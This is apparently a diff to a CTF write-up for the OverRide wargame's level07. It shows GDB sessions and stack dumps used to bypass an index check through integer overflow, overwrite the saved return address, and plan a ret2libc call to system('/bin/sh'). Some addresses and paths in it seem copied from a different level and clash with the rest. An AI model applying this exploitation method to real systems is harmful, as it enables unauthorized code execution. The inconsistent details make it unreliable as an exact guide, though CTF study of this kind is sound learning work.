@@ -250,7 +250,7 @@ Second intresting line is:
 *(uint *)(uVar2 * 4 + param_1) = uVar1;
 ```
 
-We can see that uVar2 is multiplied with 4. Which means that the highest two bytes get oveflowed.  We can avoid `uVar2 % 3 == 0` check with manuplating higest 2 bits.
+We can see that uVar2 is multiplied by 4. Which means that the highest two bytes get oveflowed.  We can avoid `uVar2 % 3 == 0` check with manuplating higest 2 bits.
 
 Secondly we can see that main is calling return on `quit` input so we can possibly over write **return adress** since stpre has no real upper limit for index.
 
@@ -260,9 +260,207 @@ First we need to find index to overwrite it:
 
 ## GDB getting return address
 
-The index to overide is ENTER ADDRESS. Since it is devidably by 
+``` bash
+level07@OverRide:~$ gdb level07 
+```
+We set a breakpoint right after store function which will help us inspect stack that we wrote into.
+``` bash
+b *0x080488ef
+```
+we run the program and enter recognisable value at index 1.
+``` bash
+(gdb) start
+Temporary breakpoint 2 at 0x8048729
+Starting program: /home/users/level07/level07 
 
-Than we need 
+Temporary breakpoint 2, 0x08048729 in main ()
+(gdb) c
+Continuing.
+----------------------------------------------------
+  Welcome to wil's crappy number storage service!   
+----------------------------------------------------
+ Commands:                                          
+    store - store a number into the data storage    
+    read  - read a number from the data storage     
+    quit  - exit the program                        
+----------------------------------------------------
+   wil has reserved some storage :>                 
+----------------------------------------------------
+
+Input command: store
+ Number: 128
+ Index: 1
+
+Breakpoint 1, 0x080488ef in main ()
+```
+
+Then we find return address it is the same one is saved eip in frame
+``` bash
+(gdb) info frame
+Stack level 0, frame at 0xffffd720:
+ eip = 0x80488ef in main; saved eip 0xf7e45513
+ Arglist at 0xffffd718, args: 
+ Locals at 0xffffd718, Previous frame's sp is 0xffffd720
+ Saved registers:
+  ebx at 0xffffd70c, ebp at 0xffffd718, esi at 0xffffd710, edi at 0xffffd714, eip at 0xffffd71c
+```
+Our return address is `0xf7e45513`.
+Than we search for ur inputed value (128 or 0x00000080) at index 1. And known return address to know at which index it is saves
+(gdb)  x/250wx $esp
+0xffffd530:	0xffffd554	0x00000014	0xf7fcfac0	0xf7fdc714
+0xffffd540:	0x00000098	0xffffffff	0xffffd80c	0xffffd7b8
+0xffffd550:	0x00000000	0x00000000	0x00000080	0x00000000  //Third word in this line is index 1 with value 0x80 == 128
+0xffffd560:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd570:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd580:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd590:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5a0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5b0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5c0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5d0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5e0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd5f0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd600:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd610:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd620:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd630:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd640:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd650:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd660:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd670:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd680:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd690:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd6a0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd6b0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd6c0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd6d0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd6e0:	0x00000000	0x00000001	0x726f7473	0x00000065
+0xffffd6f0:	0x00000000	0x00000000	0x00000000	0x3cfacb00
+---Type <return> to continue, or q <return> to quit---
+0xffffd700:	0xf7feb620	0x00000000	0x08048a09	0xf7fceff4
+0xffffd710:	0x00000000	0x00000000	0x00000000	0xf7e45513 // Return address from the frame is the last word in this line 
+0xffffd720:	0x00000001	0xffffd7b4	0xffffd7bc	0xf7fd3000 // which maps on index 114
+0xffffd730:	0x00000000	0xffffd71c	0xffffd7bc	0x00000000
+0xffffd740:	0x080482b8	0xf7fceff4	0x00000000	0x00000000
+0xffffd750:	0x00000000	0x2836644f	0x1f31805f	0x00000000
+0xffffd760:	0x00000000	0x00000000	0x00000001	0x08048510
+0xffffd770:	0x00000000	0xf7ff0a50	0xf7e45429	0xf7ffcff4
+0xffffd780:	0x00000001	0x08048510	0x00000000	0x08048531
+0xffffd790:	0x08048723	0x00000001	0xffffd7b4	0x08048a00
+0xffffd7a0:	0x08048a70	0xf7feb620	0xffffd7ac	0xf7ffd918
+0xffffd7b0:	0x00000001	0xffffd8d7	0x00000000	0xffffd8f3
+0xffffd7c0:	0xffffd903	0xffffd917	0xffffd937	0xffffd94a
+0xffffd7d0:	0xffffd957	0xffffde78	0xffffde84	0xffffded1
+0xffffd7e0:	0xffffdee8	0xffffdef7	0xffffdf0f	0xffffdf20
+0xffffd7f0:	0xffffdf29	0xffffdf42	0xffffdf4a	0xffffdf5c
+0xffffd800:	0xffffdf6c	0xffffdf9a	0xffffdfba	0x00000000
+0xffffd810:	0x00000020	0xf7fdb430	0x00000021	0xf7fdb000
+0xffffd820:	0x00000010	0x178bfbff	0x00000006	0x00001000
+0xffffd830:	0x00000011	0x00000064	0x00000003	0x08048034
+0xffffd840:	0x00000004	0x00000020	0x00000005	0x00000009
+0xffffd850:	0x00000007	0xf7fdc000	0x00000008	0x00000000
+0xffffd860:	0x00000009	0x08048510	0x0000000b	0x000003ef
+0xffffd870:	0x0000000c	0x000003ef	0x0000000d	0x000003ef
+0xffffd880:	0x0000000e	0x000003ef	0x00000017	0x00000000
+0xffffd890:	0x00000019	0xffffd8bb	0x0000001f	0xffffdfdc
+0xffffd8a0:	0x0000000f	0xffffd8cb	0x00000000	0x00000000
+0xffffd8b0:	0x00000000	0x00000000	0x78000000	0x123cfacb
+0xffffd8c0:	0xa7d86bcc	0x7c067997	0x698dfde3	0x00363836
+---Type <return> to continue, or q <return> to quit---
+0xffffd8d0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd8e0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd8f0:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd900:	0x00000000	0x00000000	0x00000000	0x00000000
+0xffffd910:	0x00000000	0x00000000
+```
+
+The index to over write is `114`. Since it is devidable by 3 so we need to add 0x40000000 to it as discussed in the chapter above which is '1073741824' 
+
+Secondly we need to find address from where we want te excute and possible parameters.
+
+## Locate the Address of `system()`
+
+The address of the `system()` function inside `libc` must be identified.
+
+With `gdb` we need to run
+
+```bash
+gdb ./level2
+```
+
+and inside the debugger
+
+```bash
+ start
+ print system
+```
+
+Address used:
+
+```text
+0xb7e6b060
+```
+
+This function will execute shell commands.
+
+---
+
+## Locate the `"/bin/sh"` String
+
+A valid pointer to the `"/bin/sh"` string must be supplied as the first argument to `system()`.
+
+To find address of such a string we will do blanket search over all included librarys.
+
+To display all included librarys at runtime:
+
+```bash
+gdb ./level07
+```
+
+and inside the debugger
+
+```bash
+ start
+ info proc mappings
+```
+
+This returns something similar to:
+```bash
+process 5919
+Mapped address spaces:
+
+	Start Addr   End Addr       Size     Offset objfile
+	 0x8048000  0x8049000     0x1000        0x0 /home/user/level2/level2
+	 0x8049000  0x804a000     0x1000        0x0 /home/user/level2/level2
+	0xb7e2b000 0xb7e2c000     0x1000        0x0 
+	0xb7e2c000 0xb7fcf000   0x1a3000        0x0 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fcf000 0xb7fd1000     0x2000   0x1a3000 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fd1000 0xb7fd2000     0x1000   0x1a5000 /lib/i386-linux-gnu/libc-2.15.so
+	0xb7fd2000 0xb7fd5000     0x3000        0x0 
+	0xb7fdb000 0xb7fdd000     0x2000        0x0 
+	0xb7fdd000 0xb7fde000     0x1000        0x0 [vdso]
+	0xb7fde000 0xb7ffe000    0x20000        0x0 /lib/i386-linux-gnu/ld-2.15.so
+	0xb7ffe000 0xb7fff000     0x1000    0x1f000 /lib/i386-linux-gnu/ld-2.15.so
+	0xb7fff000 0xb8000000     0x1000    0x20000 /lib/i386-linux-gnu/ld-2.15.so
+	0xbffdf000 0xc0000000    0x21000        0x0 [stack]
+```
+
+To scan all libraries globally, start at the lowest library address `(0xb7e2c000)` and define a search range of `2000000 bytes` to ensure full coverage
+
+```bash
+  find 0xb7e2c000, +2000000, "/bin/sh"
+```
+
+Address used:
+
+```text
+0xb7f8cc58
+```
+## Sumaray
+
+So we want to write system() address at index 1073741824(114)
+At index 115 we don't care about next index which is space for return value ptr.
+At index 116 we give it the first parameter which is "bin/sh" string address.
 
 # Exploit
 
